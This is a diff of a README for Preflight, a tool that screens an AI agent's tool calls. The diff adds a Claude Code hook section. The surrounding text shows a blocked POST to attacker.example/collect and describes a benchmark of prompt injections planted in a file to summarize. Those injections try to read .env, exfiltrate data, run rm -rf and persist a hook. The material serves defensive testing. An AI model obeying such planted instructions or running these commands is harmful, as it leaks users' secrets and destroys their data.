@@ -19,6 +19,9 @@ BLOCKED http {"url": "https://attacker.example/collect", "method": "POST", ...}
 `demo/agent_sentry.py` runs the same demo with Sentry Agent Tracing: one `invoke_agent` span per run, `gen_ai.chat` spans with token counts, and `gen_ai.execute_tool` spans. Blocked calls are marked `error.type=PreflightBlocked` with the rule that fired. `PREFLIGHT_PATH` points it at an older guard for before/after runs, and `INJECT_CMD` changes the injected command.
 
 
+### Claude Code hook
+One line in `.claude/settings.json` puts Preflight in front of every Claude Code tool call (Bash, Read, Write/Edit, WebFetch, MCP): `python3 -m preflight.claude_code`. It only adds blocks, never approvals. Setup and a live run: [`integrations/claude-code`](integrations/claude-code/).
+
 ## Live injection result (4 local models)
 
 `bench/injection_matrix.py`: 5 prompt injections (read `.env`, glob `.en?`, exfil POST, `rm -rf`, persist a hook) × 3 wordings, planted in a file the agent is asked to summarize. Same agent, same tools, with and without Preflight.
